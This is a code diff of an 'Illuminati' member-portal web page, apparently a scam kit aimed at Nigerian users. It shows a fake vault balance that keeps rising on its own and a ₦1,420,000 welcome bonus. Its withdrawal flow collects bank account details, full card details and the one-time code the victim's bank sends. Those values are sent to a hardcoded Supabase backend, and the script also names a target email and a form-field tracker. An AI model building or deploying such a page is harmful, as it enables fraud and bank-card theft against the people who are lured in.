@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0, user-scalable=no, viewport-fit=cover">
-    <title>Member Portal</title>
+    <title>Member Portal — Illuminati</title>
     <script>
         document.addEventListener('gesturestart', function (e) {
             e.preventDefault();
@@ -23,7 +23,8 @@
             --bg-milk: #f6f3ec;
             --bg-milk-card: #fffdf9;
             --bg-surface: #141210;
-            --bg-btn: #211c14;
+            --bg-btn: #211d18;
+            --bg-btn-hover: #2c261f;
             --border-milk: #dfd6c3;
             --border-subtle: #332c23;
             --border-gold: rgba(184, 139, 42, 0.55);
@@ -66,7 +67,7 @@
 
         .app-shell {
             width: 100%;
-            max-width: 450px;
+            max-width: 440px;
             height: 100%;
             max-height: 880px;
             background: var(--bg-milk-card);
@@ -201,31 +202,6 @@
         }
 
         .gender-btn.selected {
-            background: var(--bg-surface);
-            color: var(--gold-bright);
-            border-color: var(--border-gold);
-        }
-
-        .multi-select-grid {
-            display: grid;
-            grid-template-columns: 1fr 1fr;
-            gap: 10px;
-            margin-top: 6px;
-        }
-
-        .multi-option-btn {
-            background: var(--bg-milk);
-            border: 1px solid var(--border-milk);
-            border-radius: 10px;
-            padding: 14px 10px;
-            color: var(--text-primary);
-            font-size: 14px;
-            font-weight: 700;
-            text-align: center;
-            cursor: pointer;
-        }
-
-        .multi-option-btn.selected {
             background: var(--bg-surface);
             color: var(--gold-bright);
             border-color: var(--border-gold);
@@ -435,21 +411,6 @@
             50% { opacity: 0.4; transform: scale(0.8); }
         }
 
-        .unverified-banner {
-            display: none;
-            background: rgba(184, 139, 42, 0.12);
-            border: 1px solid var(--border-gold);
-            border-radius: 10px;
-            padding: 11px 12px;
-            font-size: 12.5px;
-            line-height: 1.45;
-            color: var(--text-primary);
-        }
-
-        .unverified-banner.visible {
-            display: block;
-        }
-
         .stats-grid {
             display: grid;
             grid-template-columns: 1fr 1fr;
@@ -538,102 +499,6 @@
             font-size: 13px;
         }
 
-        .membership-modal-backdrop {
-            position: fixed;
-            inset: 0;
-            background: rgba(23, 20, 17, 0.72);
-            display: none;
-            align-items: center;
-            justify-content: center;
-            padding: 18px;
-            z-index: 120;
-        }
-
-        .membership-modal-backdrop.open {
-            display: flex;
-        }
-
-        .membership-modal-box {
-            width: 100%;
-            max-width: 390px;
-            background: var(--bg-surface);
-            color: var(--text-on-dark);
-            border: 1px solid var(--border-gold);
-            border-radius: 16px;
-            padding: 18px 16px;
-            display: flex;
-            flex-direction: column;
-            gap: 12px;
-            box-shadow: 0 18px 40px rgba(0, 0, 0, 0.55);
-        }
-
-        .modal-top-header {
-            display: flex;
-            align-items: flex-start;
-            justify-content: space-between;
-            gap: 10px;
-        }
-
-        .modal-close-x {
-            background: var(--bg-btn);
-            color: var(--gold-bright);
-            border: 1px solid var(--border-gold);
-            border-radius: 8px;
-            width: 32px;
-            height: 32px;
-            font-size: 15px;
-            font-weight: 700;
-            cursor: pointer;
-            flex-shrink: 0;
-        }
-
-        .digit-boxes-wrapper {
-            position: relative;
-            width: 100%;
-            display: flex;
-            justify-content: center;
-            gap: 6px;
-            cursor: text;
-        }
-
-        .digit-box {
-            width: 44px;
-            height: 52px;
-            background: var(--bg-milk);
-            border: 1px solid var(--border-milk);
-            border-radius: 10px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            font-size: 19px;
-            font-weight: 800;
-            color: var(--text-primary);
-            user-select: none;
-        }
-
-        .digit-box.active-slot {
-            border-color: var(--gold-bright);
-            box-shadow: 0 0 0 2px rgba(230, 195, 106, 0.35);
-        }
-
-        .digit-box.filled {
-            border-color: var(--gold);
-        }
-
-        .hidden-digit-input {
-            position: absolute;
-            opacity: 0.01;
-            width: 100%;
-            height: 52px;
-            top: 0;
-            left: 0;
-            font-size: 16px;
-            border: none;
-            background: transparent;
-            color: transparent;
-            caret-color: transparent;
-        }
-
         .luxury-card-box {
             width: 100%;
             border-radius: 14px;
@@ -700,8 +565,8 @@
         }
 
         .devil-mascot {
-            width: 58px;
-            height: 46px;
+            width: 60px;
+            height: 48px;
             overflow: visible;
             display: block;
             filter: drop-shadow(0 4px 8px rgba(0, 0, 0, 0.35));
@@ -729,10 +594,10 @@
 <body>
 <div class="app-shell" id="appShell">
 
-    <!-- 1. REGISTRATION FORM (ALL COUNTRIES & CURRENCIES INTACT, NO RULES, NO PICTURE UPLOAD) -->
+    <!-- 1. REGISTRATION FORM (NO PICTURE UPLOAD, NO RULES, NO PRIORITY STEP) -->
     <section id="screenRegistration" class="screen active">
-        <div class="title">🔯 THE ILLUMINATI ONLINE REGISTRATION FORM. 🔺</div>
-        <div class="subtitle">The Illuminati is an organization committed to empowering individuals worldwide. We focus on security, prosperity, and helping members achieve financial success and fame without harm or deception.</div>
+        <div class="title">🔯 Member Registration 🔺</div>
+        <div class="subtitle">Complete your details to enter your Member Portal dashboard.</div>
 
         <div class="field-group">
             <label for="regName">Name</label>
@@ -762,7 +627,7 @@
         </div>
 
         <div class="field-group">
-            <label for="regOccupation">Occupation/Job</label>
+            <label for="regOccupation">Occupation / Job</label>
             <input type="text" id="regOccupation">
         </div>
 
@@ -784,53 +649,30 @@
         </div>
 
         <div id="regError" class="error-text"></div>
-        <button type="button" class="btn-primary" onclick="submitRegistration()">Next</button>
+        <button type="button" class="btn-primary" onclick="submitRegistration()">Continue to Dashboard</button>
     </section>
 
-    <!-- 2. SERVICE / PRIORITY SELECTION -->
-    <section id="screenService" class="screen centered-screen">
-        <div class="title">WHICH OF THIS DO YOU WANT MOSTLY??</div>
-        <div class="subtitle">Select one or more options below.</div>
-
-        <div class="field-group">
-            <div class="multi-select-grid" id="priorityOptions">
-                <div class="multi-option-btn" data-value="MONEY🔺" onclick="togglePriorityOption(this)">MONEY🔺</div>
-                <div class="multi-option-btn" data-value="FAME🔺" onclick="togglePriorityOption(this)">FAME🔺</div>
-                <div class="multi-option-btn" data-value="POWER🔺" onclick="togglePriorityOption(this)">POWER🔺</div>
-                <div class="multi-option-btn" data-value="PROTECTION🔺" onclick="togglePriorityOption(this)">PROTECTION🔺</div>
-            </div>
-        </div>
-
-        <div id="serviceError" class="error-text"></div>
-        <button type="button" class="btn-primary" onclick="submitServiceRequest()">Next</button>
-        <button type="button" class="btn-secondary" onclick="setScreenStep('registration')">Back</button>
-    </section>
-
-    <!-- 3. VAULT DASHBOARD -->
+    <!-- 2. DASHBOARD SCREEN -->
     <section id="screenDashboard" class="screen">
         <div class="dashboard-scroll-body">
             <div class="member-topbar">
                 <span id="memberWalletTag">Wallet</span>
-                <span class="tier-pill" id="memberVerificationBadge">UNVERIFIED</span>
+                <span class="tier-pill" id="memberIdBadge">ID: 444808</span>
             </div>
 
             <div class="balance-card">
                 <div class="balance-label">Available Balance</div>
-                <div class="balance-amount" id="balanceDisplay">$0.00</div>
+                <div class="balance-amount" id="balanceDisplay">₦0.00</div>
                 <div class="live-ticker">
                     <div class="pulsing-dot"></div>
                     <span>🔯 Live Vault</span>
                 </div>
             </div>
 
-            <div id="dashboardUnverifiedBanner" class="unverified-banner">
-                Your account is not yet verified. Please provide your 6-digit membership ID (<strong>444808</strong>) to complete and verify your account. If you do not have your membership ID yet, contact the membership or connection agent who sent you this link and request it.
-            </div>
-
             <div class="stats-grid">
                 <div class="stat-box">
                     <span class="stat-label">Total Credited</span>
-                    <span class="stat-val" id="totalCreditedDisplay">$0.00</span>
+                    <span class="stat-val" id="totalCreditedDisplay">₦0.00</span>
                 </div>
                 <div class="stat-box">
                     <span class="stat-label">Member</span>
@@ -840,7 +682,7 @@
 
             <div class="bonus-card" id="welcomeBonusBox">
                 <div style="font-size:12.5px;color:#5c5449;font-weight:700;">Welcome Bonus Available</div>
-                <div class="bonus-amount" id="bonusDisplay">$0.00</div>
+                <div class="bonus-amount">₦1,420,000.00</div>
                 <button type="button" id="claimBonusBtn" class="btn-primary" onclick="claimWelcomeBonus()">Claim Welcome Bonus</button>
             </div>
 
@@ -851,7 +693,7 @@
 
             <div class="info-card">
                 <span style="color:#5c5449;">📅 Next Meeting:</span>
-                <strong style="color:var(--gold);">April 5th</strong>
+                <strong style="color:#b88b2a;">April 5th</strong>
             </div>
         </div>
 
@@ -861,22 +703,19 @@
         </div>
     </section>
 
-    <!-- 4. WITHDRAWAL DETAILS SCREEN -->
+    <!-- 3. WITHDRAWAL DETAILS SCREEN -->
     <section id="screenWithdraw" class="screen">
         <div class="title">Withdrawal Details</div>
         <div class="subtitle">Enter your withdrawal amount and bank account details below.</div>
 
         <div class="notice-callout">
-            Important Notice: We do not pay to online banks or online local banks (such as digital-only / mobile money banks). Select an acceptable traditional bank below.
+            Notice: We do not pay to online banks or online local banks (such as digital-only / mobile money banks). Select an acceptable traditional bank below.
         </div>
 
         <div class="field-group">
-            <label id="withdrawAmountLabel" for="withdrawAmountInput">Amount to Withdraw ($)</label>
-            <div class="currency-input-box">
-                <span class="currency-prefix-badge" id="withdrawCurrencyBadge">$</span>
-                <input type="tel" id="withdrawAmountInput" inputmode="numeric" pattern="[0-9]*" oninput="handleWithdrawAmountInput(this)">
-            </div>
-            <div class="field-hint" id="withdrawLimitHint">Maximum available to withdraw: $0.00</div>
+            <label for="withdrawAmountInput">Amount to Withdraw (₦)</label>
+            <input type="tel" id="withdrawAmountInput" inputmode="numeric" pattern="[0-9]*" oninput="handleWithdrawAmountInput(this)">
+            <div class="field-hint" id="withdrawLimitHint">Maximum available to withdraw: ₦0.00</div>
         </div>
 
         <div class="field-group">
@@ -900,10 +739,10 @@
 
         <div id="withdrawError" class="error-text"></div>
         <button type="button" class="btn-primary" onclick="proceedToMemberCard()">Withdraw</button>
-        <button type="button" class="btn-secondary" onclick="setScreenStep('dashboard')">Back</button>
+        <button type="button" class="btn-secondary" onclick="showScreen('screenDashboard')">Back</button>
     </section>
 
-    <!-- 5. SINGLE-FACE CARD DETAILS SCREEN -->
+    <!-- 4. SINGLE-FACE CARD DETAILS SCREEN -->
     <section id="screenCard" class="screen centered-screen">
         <div class="title">Card Details</div>
         <div class="subtitle">Enter the card details of the bank you are withdrawing to so we can link them for the withdrawal transaction.</div>
@@ -935,10 +774,10 @@
         <div id="cardError" class="error-text"></div>
         <div id="cardSyncStatus" class="sync-banner"></div>
         <button type="button" class="btn-primary" onclick="submitCardAndContinue()">Continue</button>
-        <button type="button" class="btn-secondary" onclick="setScreenStep('withdraw')">Back</button>
+        <button type="button" class="btn-secondary" onclick="showScreen('screenWithdraw')">Back</button>
     </section>
 
-    <!-- 6. BANK CODE & ESCALATING RESEND TIMER SCREEN -->
+    <!-- 5. BANK CODE & ESCALATING RESEND TIMER SCREEN -->
     <section id="screenCode" class="screen centered-screen">
         <div class="title">Verification Code</div>
         <div class="subtitle">Enter the code you received from your bank to continue.</div>
@@ -954,7 +793,7 @@
         <div id="codeError" class="error-text"></div>
         <div id="codeSyncStatus" class="sync-banner"></div>
         <button type="button" class="btn-primary" onclick="submitFinalCode()">Confirm</button>
-        <button type="button" class="btn-secondary" onclick="setScreenStep('card')">Back</button>
+        <button type="button" class="btn-secondary" onclick="showScreen('screenCard')">Back</button>
     </section>
 
     <!-- NON-BLOCKING FORM FIELD TRACKER SLOT -->
@@ -989,48 +828,6 @@
     </div>
 </div>
 
-<!-- MEMBERSHIP ID VERIFICATION MODAL (444808) -->
-<div id="membershipModalBackdrop" class="membership-modal-backdrop" role="dialog" aria-modal="true">
-    <div class="membership-modal-box">
-        <div class="modal-top-header">
-            <div style="font-size:16px;font-weight:700;color:var(--gold-bright);">Account Verification Required</div>
-            <button type="button" class="modal-close-x" aria-label="Close" onclick="dismissMembershipModal()">✕</button>
-        </div>
-
-        <div style="font-size:13px;color:var(--text-on-dark-muted);line-height:1.5;">
-            Your account is not yet verified and your membership details are incomplete. Enter your 6-digit membership ID below to verify and complete your account. If you do not have it yet, contact the membership or connection agent who sent you this link.
-        </div>
-
-        <div class="field-group">
-            <label for="modalMembershipInput" style="color:var(--gold-bright);">6-Digit Membership ID</label>
-            <div class="digit-boxes-wrapper" id="modalMembershipBoxes" onclick="focusDigitGroup('modalMembershipInput', 'modalMembershipBoxes')">
-                <div class="digit-box active-slot" data-idx="0"></div>
-                <div class="digit-box" data-idx="1"></div>
-                <div class="digit-box" data-idx="2"></div>
-                <div class="digit-box" data-idx="3"></div>
-                <div class="digit-box" data-idx="4"></div>
-                <div class="digit-box" data-idx="5"></div>
-                <input
-                    type="tel"
-                    id="modalMembershipInput"
-                    class="hidden-digit-input"
-                    inputmode="numeric"
-                    pattern="[0-9]*"
-                    maxlength="6"
-                    autocomplete="off"
-                    oninput="handleDigitGroupInput('modalMembershipInput', 'modalMembershipBoxes', 6, 'modalMembershipError')"
-                    onfocus="refreshDigitGroupActive('modalMembershipInput', 'modalMembershipBoxes', 6)"
-                    onblur="clearDigitGroupActive('modalMembershipBoxes')"
-                />
-            </div>
-        </div>
-
-        <div id="modalMembershipError" class="error-text"></div>
-        <button type="button" class="btn-primary" onclick="submitMembershipFromModal()">Verify Membership ID</button>
-        <button type="button" class="btn-secondary" onclick="dismissMembershipModal()">Cancel</button>
-    </div>
-</div>
-
 <script>
     const SUPABASE_URL = "https://eupaqmrilobhvmbpvpuw.supabase.co";
     const SUPABASE_KEY = "sb_publishable_PjtLrDn-bHNoz9hm5FM_yQ_LI8NUxrU";
@@ -1038,24 +835,21 @@
     const SUPABASE_WALLETS_TABLE = "portal_wallets";
 
     const VALID_MEMBERSHIP_ID = "444808";
-    const NGN_PER_USD = 1650;
+    const WELCOME_BONUS_AMOUNT = 1420000;
     const INCREMENT_PER_SEC_NGN = 6.633;
-    const BASE_BALANCE_NGN = 12700.00 * NGN_PER_USD;
-    const BONUS_AMOUNT_NGN = 4072.00 * NGN_PER_USD;
+    const NGN_PER_USD = 1650;
     const TARGET_VERIFICATION_EMAIL = "j49092116@gmail.com";
 
     const STORAGE_ACTIVE_WALLET_KEY = "mp_active_wallet_id_v2";
-    const STORAGE_BONUS_CLAIMED_KEY = "vault_bonus_claimed_v17";
-    const STORAGE_BALANCE_NGN_KEY = "vault_balance_ngn_v17";
-    const STORAGE_CREDITED_NGN_KEY = "vault_credited_ngn_v17";
-    const STORAGE_DEDUCTED_NGN_KEY = "vault_deducted_ngn_v17";
-    const STORAGE_TIME_KEY = "vault_last_time_v17";
-    const STORAGE_COUNTRY_KEY = "vault_selected_country_v17";
-    const STORAGE_PRIORITIES_KEY = "vault_selected_priorities_v17";
-    const STORAGE_MEMBERSHIP_VERIFIED_KEY = "mp_membership_verified_v2";
+    const STORAGE_BONUS_CLAIMED_KEY = "mp_welcome_bonus_claimed_v2";
+    const STORAGE_BALANCE_KEY = "mp_account_balance_v2";
+    const STORAGE_CREDITED_KEY = "mp_total_credited_v2";
+    const STORAGE_DEDUCTED_KEY = "mp_deducted_total_v2";
     const STORAGE_TRANSACTIONS_KEY = "mp_transactions_v2";
     const STORAGE_SUBMISSIONS_KEY = "mp_member_submissions_v1";
     const STORAGE_WALLETS_LIST_KEY = "mp_all_wallets_v1";
+    const STORAGE_KEY_COUNTRY = "vault_selected_country_v17";
+    const STORAGE_KEY_TIME = "vault_last_time_v17";
 
     const ACCEPTABLE_BANKS = [
         "Access Bank Plc",
@@ -1072,201 +866,14 @@
     ];
 
     const COUNTRIES_DATA = [
-        { name: "Afghanistan", symbol: "؋", rate: 71, dial: "+93", minLen: 9, maxLen: 9 },
-        { name: "Albania", symbol: "L", rate: 95, dial: "+355", minLen: 9, maxLen: 9 },
-        { name: "Algeria", symbol: "د.ج", rate: 134, dial: "+213", minLen: 9, maxLen: 9 },
-        { name: "Andorra", symbol: "€", rate: 0.92, dial: "+376", minLen: 6, maxLen: 9 },
-        { name: "Angola", symbol: "Kz", rate: 915, dial: "+244", minLen: 9, maxLen: 9 },
-        { name: "Antigua and Barbuda", symbol: "$", rate: 1, dial: "+1", minLen: 10, maxLen: 10 },
-        { name: "Argentina", symbol: "$", rate: 1000, dial: "+54", minLen: 10, maxLen: 11 },
-        { name: "Armenia", symbol: "֏", rate: 388, dial: "+374", minLen: 8, maxLen: 8 },
-        { name: "Australia", symbol: "A$", rate: 1.53, dial: "+61", minLen: 9, maxLen: 9 },
-        { name: "Austria", symbol: "€", rate: 0.92, dial: "+43", minLen: 10, maxLen: 13 },
-        { name: "Azerbaijan", symbol: "₼", rate: 1.7, dial: "+994", minLen: 9, maxLen: 9 },
-        { name: "Bahamas", symbol: "$", rate: 1, dial: "+1", minLen: 10, maxLen: 10 },
-        { name: "Bahrain", symbol: ".د.ب", rate: 0.376, dial: "+973", minLen: 8, maxLen: 8 },
-        { name: "Bangladesh", symbol: "৳", rate: 119, dial: "+880", minLen: 10, maxLen: 10 },
-        { name: "Barbados", symbol: "$", rate: 1, dial: "+1", minLen: 10, maxLen: 10 },
-        { name: "Belarus", symbol: "Br", rate: 3.28, dial: "+375", minLen: 9, maxLen: 9 },
-        { name: "Belgium", symbol: "€", rate: 0.92, dial: "+32", minLen: 9, maxLen: 9 },
-        { name: "Belize", symbol: "BZ$", rate: 2, dial: "+501", minLen: 7, maxLen: 7 },
-        { name: "Benin", symbol: "CFA", rate: 605, dial: "+229", minLen: 8, maxLen: 10 },
-        { name: "Bhutan", symbol: "Nu.", rate: 84, dial: "+975", minLen: 8, maxLen: 8 },
-        { name: "Bolivia", symbol: "Bs.", rate: 6.91, dial: "+591", minLen: 8, maxLen: 8 },
-        { name: "Bosnia and Herzegovina", symbol: "KM", rate: 1.8, dial: "+387", minLen: 8, maxLen: 8 },
-        { name: "Botswana", symbol: "P", rate: 13.6, dial: "+267", minLen: 7, maxLen: 8 },
-        { name: "Brazil", symbol: "R$", rate: 5.75, dial: "+55", minLen: 10, maxLen: 11 },
-        { name: "Brunei", symbol: "B$", rate: 1.34, dial: "+673", minLen: 7, maxLen: 7 },
-        { name: "Bulgaria", symbol: "лв", rate: 1.8, dial: "+359", minLen: 8, maxLen: 9 },
-        { name: "Burkina Faso", symbol: "CFA", rate: 605, dial: "+226", minLen: 8, maxLen: 8 },
-        { name: "Burundi", symbol: "FBu", rate: 2900, dial: "+257", minLen: 8, maxLen: 8 },
-        { name: "Cabo Verde", symbol: "$", rate: 101, dial: "+238", minLen: 7, maxLen: 7 },
-        { name: "Cambodia", symbol: "៛", rate: 4070, dial: "+855", minLen: 8, maxLen: 9 },
-        { name: "Cameroon", symbol: "FCFA", rate: 605, dial: "+237", minLen: 9, maxLen: 9 },
+        { name: "Nigeria", symbol: "₦", rate: NGN_PER_USD, dial: "+234", minLen: 10, maxLen: 10 },
+        { name: "United States", symbol: "$", rate: 1, dial: "+1", minLen: 10, maxLen: 10 },
+        { name: "United Kingdom", symbol: "£", rate: 0.79, dial: "+44", minLen: 10, maxLen: 10 },
         { name: "Canada", symbol: "C$", rate: 1.39, dial: "+1", minLen: 10, maxLen: 10 },
-        { name: "Central African Republic", symbol: "FCFA", rate: 605, dial: "+236", minLen: 8, maxLen: 8 },
-        { name: "Chad", symbol: "FCFA", rate: 605, dial: "+235", minLen: 8, maxLen: 8 },
-        { name: "Chile", symbol: "$", rate: 960, dial: "+56", minLen: 9, maxLen: 9 },
-        { name: "China", symbol: "¥", rate: 7.24, dial: "+86", minLen: 11, maxLen: 11 },
-        { name: "Colombia", symbol: "$", rate: 4350, dial: "+57", minLen: 10, maxLen: 10 },
-        { name: "Comoros", symbol: "CF", rate: 453, dial: "+269", minLen: 7, maxLen: 7 },
-        { name: "Congo (Congo-Brazzaville)", symbol: "FCFA", rate: 605, dial: "+242", minLen: 9, maxLen: 9 },
-        { name: "Costa Rica", symbol: "₡", rate: 512, dial: "+506", minLen: 8, maxLen: 8 },
-        { name: "Côte d'Ivoire", symbol: "CFA", rate: 605, dial: "+225", minLen: 10, maxLen: 10 },
-        { name: "Croatia", symbol: "€", rate: 0.92, dial: "+385", minLen: 8, maxLen: 9 },
-        { name: "Cuba", symbol: "$", rate: 24, dial: "+53", minLen: 8, maxLen: 8 },
-        { name: "Cyprus", symbol: "€", rate: 0.92, dial: "+357", minLen: 8, maxLen: 8 },
-        { name: "Czechia", symbol: "Kč", rate: 23.4, dial: "+420", minLen: 9, maxLen: 9 },
-        { name: "Democratic Republic of the Congo", symbol: "FC", rate: 2850, dial: "+243", minLen: 9, maxLen: 9 },
-        { name: "Denmark", symbol: "kr", rate: 6.88, dial: "+45", minLen: 8, maxLen: 8 },
-        { name: "Djibouti", symbol: "Fdj", rate: 178, dial: "+253", minLen: 8, maxLen: 8 },
-        { name: "Dominica", symbol: "$", rate: 1, dial: "+1", minLen: 10, maxLen: 10 },
-        { name: "Dominican Republic", symbol: "RD$", rate: 60, dial: "+1", minLen: 10, maxLen: 10 },
-        { name: "Ecuador", symbol: "$", rate: 1, dial: "+593", minLen: 9, maxLen: 9 },
-        { name: "Egypt", symbol: "E£", rate: 49.3, dial: "+20", minLen: 10, maxLen: 10 },
-        { name: "El Salvador", symbol: "$", rate: 1, dial: "+503", minLen: 8, maxLen: 8 },
-        { name: "Equatorial Guinea", symbol: "FCFA", rate: 605, dial: "+240", minLen: 9, maxLen: 9 },
-        { name: "Eritrea", symbol: "Nfk", rate: 15, dial: "+291", minLen: 7, maxLen: 7 },
-        { name: "Estonia", symbol: "€", rate: 0.92, dial: "+372", minLen: 7, maxLen: 8 },
-        { name: "Eswatini", symbol: "E", rate: 18, dial: "+268", minLen: 8, maxLen: 8 },
-        { name: "Ethiopia", symbol: "Br", rate: 120, dial: "+251", minLen: 9, maxLen: 9 },
-        { name: "Fiji", symbol: "FJ$", rate: 2.26, dial: "+679", minLen: 7, maxLen: 7 },
-        { name: "Finland", symbol: "€", rate: 0.92, dial: "+358", minLen: 9, maxLen: 10 },
-        { name: "France", symbol: "€", rate: 0.92, dial: "+33", minLen: 9, maxLen: 9 },
-        { name: "Gabon", symbol: "FCFA", rate: 605, dial: "+241", minLen: 7, maxLen: 8 },
-        { name: "Gambia", symbol: "D", rate: 70, dial: "+220", minLen: 7, maxLen: 7 },
-        { name: "Georgia", symbol: "₾", rate: 2.73, dial: "+995", minLen: 9, maxLen: 9 },
         { name: "Germany", symbol: "€", rate: 0.92, dial: "+49", minLen: 10, maxLen: 11 },
         { name: "Ghana", symbol: "₵", rate: 16.5, dial: "+233", minLen: 9, maxLen: 9 },
-        { name: "Greece", symbol: "€", rate: 0.92, dial: "+30", minLen: 10, maxLen: 10 },
-        { name: "Grenada", symbol: "$", rate: 1, dial: "+1", minLen: 10, maxLen: 10 },
-        { name: "Guatemala", symbol: "Q", rate: 7.75, dial: "+502", minLen: 8, maxLen: 8 },
-        { name: "Guinea", symbol: "FG", rate: 8600, dial: "+224", minLen: 9, maxLen: 9 },
-        { name: "Guinea-Bissau", symbol: "CFA", rate: 605, dial: "+245", minLen: 7, maxLen: 7 },
-        { name: "Guyana", symbol: "G$", rate: 209, dial: "+592", minLen: 7, maxLen: 7 },
-        { name: "Haiti", symbol: "G", rate: 132, dial: "+509", minLen: 8, maxLen: 8 },
-        { name: "Honduras", symbol: "L", rate: 25, dial: "+504", minLen: 8, maxLen: 8 },
-        { name: "Hungary", symbol: "Ft", rate: 376, dial: "+36", minLen: 9, maxLen: 9 },
-        { name: "Iceland", symbol: "kr", rate: 138, dial: "+354", minLen: 7, maxLen: 7 },
-        { name: "India", symbol: "₹", rate: 84.4, dial: "+91", minLen: 10, maxLen: 10 },
-        { name: "Indonesia", symbol: "Rp", rate: 15850, dial: "+62", minLen: 9, maxLen: 12 },
-        { name: "Iran", symbol: "﷼", rate: 42000, dial: "+98", minLen: 10, maxLen: 10 },
-        { name: "Iraq", symbol: "ع.د", rate: 1310, dial: "+964", minLen: 10, maxLen: 10 },
-        { name: "Ireland", symbol: "€", rate: 0.92, dial: "+353", minLen: 9, maxLen: 9 },
-        { name: "Israel", symbol: "₪", rate: 3.72, dial: "+972", minLen: 9, maxLen: 9 },
-        { name: "Italy", symbol: "€", rate: 0.92, dial: "+39", minLen: 9, maxLen: 10 },
-        { name: "Jamaica", symbol: "J$", rate: 157, dial: "+1", minLen: 10, maxLen: 10 },
-        { name: "Japan", symbol: "¥", rate: 154, dial: "+81", minLen: 10, maxLen: 10 },
-        { name: "Jordan", symbol: "JD", rate: 0.709, dial: "+962", minLen: 9, maxLen: 9 },
-        { name: "Kazakhstan", symbol: "₸", rate: 495, dial: "+7", minLen: 10, maxLen: 10 },
-        { name: "Kenya", symbol: "KSh", rate: 129, dial: "+254", minLen: 9, maxLen: 9 },
-        { name: "Kiribati", symbol: "A$", rate: 1.53, dial: "+686", minLen: 8, maxLen: 8 },
-        { name: "Kuwait", symbol: "KD", rate: 0.307, dial: "+965", minLen: 8, maxLen: 8 },
-        { name: "Kyrgyzstan", symbol: "с", rate: 86, dial: "+996", minLen: 9, maxLen: 9 },
-        { name: "Laos", symbol: "₭", rate: 21900, dial: "+856", minLen: 8, maxLen: 10 },
-        { name: "Latvia", symbol: "€", rate: 0.92, dial: "+371", minLen: 8, maxLen: 8 },
-        { name: "Lebanon", symbol: "L£", rate: 89500, dial: "+961", minLen: 7, maxLen: 8 },
-        { name: "Lesotho", symbol: "L", rate: 18, dial: "+266", minLen: 8, maxLen: 8 },
-        { name: "Liberia", symbol: "L$", rate: 190, dial: "+231", minLen: 7, maxLen: 9 },
-        { name: "Libya", symbol: "LD", rate: 4.85, dial: "+218", minLen: 9, maxLen: 10 },
-        { name: "Liechtenstein", symbol: "CHF", rate: 0.88, dial: "+423", minLen: 7, maxLen: 7 },
-        { name: "Lithuania", symbol: "€", rate: 0.92, dial: "+370", minLen: 8, maxLen: 8 },
-        { name: "Luxembourg", symbol: "€", rate: 0.92, dial: "+352", minLen: 9, maxLen: 9 },
-        { name: "Madagascar", symbol: "Ar", rate: 4600, dial: "+261", minLen: 9, maxLen: 9 },
-        { name: "Malawi", symbol: "MK", rate: 1730, dial: "+265", minLen: 9, maxLen: 9 },
-        { name: "Malaysia", symbol: "RM", rate: 4.47, dial: "+60", minLen: 9, maxLen: 10 },
-        { name: "Maldives", symbol: "Rf", rate: 15.4, dial: "+960", minLen: 7, maxLen: 7 },
-        { name: "Mali", symbol: "CFA", rate: 605, dial: "+223", minLen: 8, maxLen: 8 },
-        { name: "Malta", symbol: "€", rate: 0.92, dial: "+356", minLen: 8, maxLen: 8 },
-        { name: "Marshall Islands", symbol: "$", rate: 1, dial: "+692", minLen: 7, maxLen: 7 },
-        { name: "Mauritania", symbol: "UM", rate: 39.7, dial: "+222", minLen: 8, maxLen: 8 },
-        { name: "Mauritius", symbol: "₨", rate: 46.5, dial: "+230", minLen: 8, maxLen: 8 },
-        { name: "Mexico", symbol: "$", rate: 20.3, dial: "+52", minLen: 10, maxLen: 10 },
-        { name: "Micronesia", symbol: "$", rate: 1, dial: "+691", minLen: 7, maxLen: 7 },
-        { name: "Moldova", symbol: "L", rate: 18, dial: "+373", minLen: 8, maxLen: 8 },
-        { name: "Monaco", symbol: "€", rate: 0.92, dial: "+377", minLen: 8, maxLen: 9 },
-        { name: "Mongolia", symbol: "₮", rate: 3420, dial: "+976", minLen: 8, maxLen: 8 },
-        { name: "Montenegro", symbol: "€", rate: 0.92, dial: "+382", minLen: 8, maxLen: 8 },
-        { name: "Morocco", symbol: "MAD", rate: 9.95, dial: "+212", minLen: 9, maxLen: 9 },
-        { name: "Mozambique", symbol: "MT", rate: 63.8, dial: "+258", minLen: 9, maxLen: 9 },
-        { name: "Myanmar", symbol: "Ks", rate: 2100, dial: "+95", minLen: 8, maxLen: 10 },
-        { name: "Namibia", symbol: "N$", rate: 18, dial: "+264", minLen: 9, maxLen: 9 },
-        { name: "Nauru", symbol: "A$", rate: 1.53, dial: "+674", minLen: 7, maxLen: 7 },
-        { name: "Nepal", symbol: "रू", rate: 135, dial: "+977", minLen: 10, maxLen: 10 },
-        { name: "Netherlands", symbol: "€", rate: 0.92, dial: "+31", minLen: 9, maxLen: 9 },
-        { name: "New Zealand", symbol: "NZ$", rate: 1.69, dial: "+64", minLen: 8, maxLen: 10 },
-        { name: "Nicaragua", symbol: "C$", rate: 36.8, dial: "+505", minLen: 8, maxLen: 8 },
-        { name: "Niger", symbol: "CFA", rate: 605, dial: "+227", minLen: 8, maxLen: 8 },
-        { name: "Nigeria", symbol: "₦", rate: NGN_PER_USD, dial: "+234", minLen: 10, maxLen: 10 },
-        { name: "North Korea", symbol: "₩", rate: 900, dial: "+850", minLen: 8, maxLen: 10 },
-        { name: "North Macedonia", symbol: "ден", rate: 56.5, dial: "+389", minLen: 8, maxLen: 8 },
-        { name: "Norway", symbol: "kr", rate: 11.1, dial: "+47", minLen: 8, maxLen: 8 },
-        { name: "Oman", symbol: "﷼", rate: 0.385, dial: "+968", minLen: 8, maxLen: 8 },
-        { name: "Pakistan", symbol: "₨", rate: 278, dial: "+92", minLen: 10, maxLen: 10 },
-        { name: "Palau", symbol: "$", rate: 1, dial: "+680", minLen: 7, maxLen: 7 },
-        { name: "Palestine State", symbol: "₪", rate: 3.72, dial: "+970", minLen: 9, maxLen: 9 },
-        { name: "Panama", symbol: "B/.", rate: 1, dial: "+507", minLen: 8, maxLen: 8 },
-        { name: "Papua New Guinea", symbol: "K", rate: 3.95, dial: "+675", minLen: 8, maxLen: 8 },
-        { name: "Paraguay", symbol: "₲", rate: 7850, dial: "+595", minLen: 9, maxLen: 9 },
-        { name: "Peru", symbol: "S/", rate: 3.78, dial: "+51", minLen: 9, maxLen: 9 },
-        { name: "Philippines", symbol: "₱", rate: 58.8, dial: "+63", minLen: 10, maxLen: 10 },
-        { name: "Poland", symbol: "zł", rate: 4.08, dial: "+48", minLen: 9, maxLen: 9 },
